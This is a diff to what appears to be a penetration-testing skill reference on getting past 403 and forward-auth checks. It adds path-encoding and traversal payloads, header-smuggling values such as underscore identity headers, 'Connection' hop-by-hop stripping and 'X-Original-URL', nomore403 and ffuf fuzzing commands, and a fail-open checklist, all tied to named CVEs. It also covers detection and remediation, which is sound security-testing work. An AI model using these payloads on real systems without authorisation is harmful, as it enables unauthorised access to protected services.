@@ -28,17 +28,23 @@ Every technique is paired with the defense it defeats and the observable it leav
 | proxy ACL matching a literal path | `/admin/`, `/admin/.`, `/admin//`, `/./admin`, `/admin%20`, `/admin..;/`, `/admin.json`, case toggles | trailing/dot/encoded-space on protected route |
 | front-end decodes once, app decodes twice | `%2e%2e`, `%252e%252e`, `%2f`, `%252f`, overlong `%c0%ae` | high decode-depth in URL |
 | matcher that mishandles encoded restricted chars | `%2f %5c %00 %3b %3f %23` inside the path | **Traefik CVE-2025-66490** (`Path`/`PathPrefix`/`PathRegex`) |
-| upstream `try_files` treating encoded `\` as separator | `/do%5ccuments/secret`, `/documents%5c..%5cadmin` | **Caddy GHSA-4xrr-hq4w-6vf4** |
-| nginx `proxy_pass` decode+normalize differential | `/static../app/config`, missing trailing slash on the proxied location | **off-by-slash** source leak (Joshua Rogers) |
+| front proxy blocks `/secret`; upstream Caddy file matcher's glob ignores an escaped normal char | `/secre%5ct/secret.txt` (GHSA PoC) | **Caddy CVE-2026-27585** (<2.11.1, GHSA-4xrr-hq4w-6vf4) |
+| nginx `proxy_pass` **with a URI** forwards the decoded, normalized path | `location /1/ { proxy_pass http://127.0.0.1:8080/; }` + `/1/x%2F%2E%2E%2F` → backend `/` | Joshua Rogers, 2025-02-15 |
+| nginx `alias` off-by-slash (location without trailing slash, alias with one) | `location /static { alias /home/app/static/; }` + `/static../settings.py` | Orange Tsai, BH USA 2018 |
+| Apache `<Files>` ACL + PHP via mod_proxy | `/admin.php%3Fooo.php` | Apache Confusion Attacks (Orange Tsai, 2024) |
+| front tier exempts a prefix, back tier decodes twice | `/unauth/%252e%252e/php/ztp_gate.php/PAN_help/x.css` | **PAN-OS CVE-2025-0108** |
+| framework middleware matches a different string than the router | `x-middleware-subrequest`, `.rsc`, `/_next/data/...json`, `/%61dmin`, `%2561`, `//admin`, absolute-form target, trailing `/` on actuator | Next.js / Astro / Nuxt / Fastify / Spring Boot CVEs — see SKILL.md *Framework middleware / router bypass* |
 | matrix-param / semicolon smuggling | `/..;/admin`, `/admin;/`, `/public/..;/admin` | `;` segments in path |
 
 ## 4. Reverse-proxy header smuggling (forward-auth bypass)
 
 | Defeats | Technique | CVE class |
 |---|---|---|
-| forward-auth that trusts an identity header the proxy *should* strip | send the trusted header yourself; abuse hop-by-hop stripping via `Connection: <header>` | **Fabio CVE-2025-48865** |
-| header-name normalization gap (`_` vs `-`) | send `X_Forwarded_User` vs `X-Forwarded-User` — one tier normalizes, the other reads the raw | **OAuth2-proxy CVE-2025-64484**, Apache CVE-2022-31813 pattern |
-| outpost/internal endpoints exempted from auth | reach an internal path the forward-auth integration doesn't protect | **Authentik GHSA-55mc-jpww-xm3p** |
+| backend trusts proxy-added `X-Forwarded-*`; client can make the proxy *remove* them | `Connection: close, X-Forwarded-Host` (hop-by-hop list) | **Fabio CVE-2025-48865** (<1.6.6), **Traefik CVE-2024-45410**, Apache CVE-2022-31813 |
+| header-name normalization gap (`_` vs `-`) | `X_Forwarded_Email: admin@target` passes the proxy filter; WSGI/PHP backend reads it as `X-Forwarded-Email` | **OAuth2-Proxy CVE-2025-64484** (<7.13.0) |
+| outpost/internal endpoints exempted from auth | `/outpost.goauthentik.io` prefix + encoded traversal, nginx normalizes to a protected upstream | **authentik CVE-2026-160086** (GHSA-55mc-jpww-xm3p) |
+| auth server reads the target from a client header | `X-Original-URL: /<public path of another app>` to an nginx `auth_request` endpoint | **Tinyauth CVE-2026-137182** |
+| IP trust with a non-IP value | `X-Forwarded-For: a` skipped password login | **authentik CVE-2024-47070** |
 
 Confirm scope before attacking proxy infrastructure; many of these touch shared gateways.
 
@@ -80,7 +86,8 @@ race:   submit confirm before the deny commits (godmode-race-condition)
 ## 9. Automation
 
 ```bash
-nomore403 -u https://target/admin            # 8 technique families, baselined
+nomore403 -u https://target/admin                       # auto-calibrated baseline, all technique families
+nomore403 -u https://target/admin -k absolute-uri,hop-by-hop,midpaths   # selected families (-k)
 dontgo403 / 403jump / BypassFuzzer           # equivalents
 ffuf -u https://target/admin -H "X-Forwarded-For: FUZZ" -w ips.txt -mc 200   # header fuzz
 # Autorize: low-priv token = test identity, browse high-priv, review every "Bypassed!"
@@ -88,6 +95,18 @@ ffuf -u https://target/admin -H "X-Forwarded-For: FUZZ" -w ips.txt -mc 200   # h
 ```
 
 ---
+
+## 10. Forward-auth fail-open checklist
+
+```text
+[ ] no session cookie        [ ] malformed / truncated / duplicated session cookie
+[ ] X-Forwarded-For: a | empty | unknown | 127.0.0.1
+[ ] underscore identity headers: X_Forwarded_User / X_Forwarded_Email / X_Remote_User
+[ ] Connection: close, X-Forwarded-For, X-Real-IP, Forwarded   (proxy strips them)
+[ ] client-supplied X-Original-URL / X-Original-URI to the auth_request endpoint
+[ ] exempt prefixes (/outpost.*, /oauth2/, /.well-known/, /static/) + %2F / %2e%2e traversal
+```
+Sources: cvelistV5 records cited in section 4; Praetorian OAuth2-Proxy advisory (2026-04-29).
 
 ## Detection note (for the report)
 Each bypass leaves a precise tell: a loopback IP in a client header, high URL decode-depth, encoded separators (`%2f`/`%5c`/`%23`) on a protected route, rewrite/override headers from outside, unusual verbs on admin paths, role fields in request bodies, or out-of-order flow endpoints. The finding is **which tier disagreed with which** — name it (e.g. "Traefik `PathPrefix` matched `/app` but the backend routed `/app%2f..%2fadmin` to `/admin`"), because the remediation is to canonicalize *before* authorizing and to enforce the check at the application/data layer, not the proxy.
